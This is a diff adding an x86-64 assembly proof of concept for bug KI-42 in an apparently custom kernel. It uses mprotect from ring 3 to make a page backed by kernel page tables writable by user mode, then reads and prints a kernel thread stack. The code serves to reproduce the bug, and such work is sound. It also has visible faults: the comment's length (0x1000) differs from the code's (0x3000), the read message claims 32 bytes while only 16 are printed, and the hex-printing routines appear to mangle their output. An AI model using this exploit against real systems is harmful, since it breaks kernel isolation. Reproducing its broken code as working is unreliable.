@@ -1,0 +1,109 @@
+; Local aid for KI-42 (WP-11b-realtek-wired-nic-fix4) - NOT part of the tree.
+; Ring-3 proof of the isolation gap.  On a default boot the regions
+; 0x600000-0x800000 and 0xA00000-0xC00000 hold kthread stacks and are 4 KiB
+; page tables in the kernel before the first user process exists.  A user
+; address space links the same tables, so mprotect() on such an address used
+; to set USER|WRITE on the kernel's own leaf, and ring 3 could read the
+; kernel stack page directly.
+;
+; Syscalls: 1=write 16=exit2 32=mprotect
+bits 64
+global _start
+section .text
+
+; puts(rdi=buf, rsi=len) -> write(1, buf, len)
+puts:
+    mov rdx, rsi
+    mov rsi, rdi
+    mov rdi, 1
+    mov rax, 1
+    int 0x80
+    ret
+
+; puthex(rdi=value): "0x" + 16 hex digits + newline (scratch on the stack)
+puthex:
+    lea rsi, [rsp-0x40]
+    mov byte [rsi], '0'
+    mov byte [rsi+1], 'x'
+    mov rcx, 16
+    mov rax, rdi
+.lh:
+    rol rax, 4
+    mov rdx, rax
+    and rdx, 15
+    lea r8, [rel hxd]
+    mov dl, [r8 + rdx]
+    mov [rsi+rcx+1], dl
+    dec rcx
+    jnz .lh
+    mov byte [rsi+18], 10
+    mov rdi, rsi
+    mov rsi, 19
+    call puts
+    ret
+
+; puthexbytes(rdi=addr): 16 bytes at addr as "XX XX .. XX" + newline (ring-3 reads)
+puthexbytes:
+    lea r9, [rsp-0x40]
+    xor rcx, rcx
+.lb:
+    xor rax, rax
+    mov al, [rdi+rcx]
+    rol rax, 4
+    mov rdx, rax
+    and rdx, 15
+    lea r8, [rel hxd]
+    mov dl, [r8 + rdx]
+    mov [r9], dl
+    mov rdx, rax
+    and rdx, 15
+    mov dl, [r8+rdx]
+    mov [r9+1], dl
+    mov byte [r9+2], ' '
+    add r9, 3
+    inc rcx
+    cmp rcx, 16
+    jne .lb
+    lea r9, [rsp-0x40]
+    mov byte [r9+47], 10
+    mov rdi, r9
+    mov rsi, 48
+    call puts
+    ret
+
+_start:
+    lea rdi, [rel msg_start]
+    mov rsi, msg_start.len
+    call puts
+
+    ; 1. mprotect(0x601000, 0x1000, PROT_READ|PROT_WRITE)
+    mov rax, 32
+    mov rdi, 0x601000
+    mov rsi, 0x3000
+    mov rdx, 3
+    int 0x80
+    mov rdi, rax
+    call puthex
+
+    ; 2. read the page straight from ring 3
+    lea rdi, [rel msg_read]
+    mov rsi, msg_read.len
+    call puts
+    mov rdi, 0x603FC0
+    call puthexbytes
+
+    lea rdi, [rel msg_done]
+    mov rsi, msg_done.len
+    call puts
+    mov rax, 16
+    xor rdi, rdi
+    int 0x80
+
+section .rodata
+hxd: db "0123456789abcdef"
+msg_start: db "ki42poc: mprotect(0x601000, 0x3000, RW) -> ", 10
+    .len equ $ - msg_start
+msg_read: db "ki42poc: ring-3 read of 0x603FC0..0x603FDF (kthread stack top - 64):", 10
+    .len equ $ - msg_read
+msg_done: db "ki42poc: read returned - the kthread stack page is readable from ring 3", 10
+    .len equ $ - msg_done
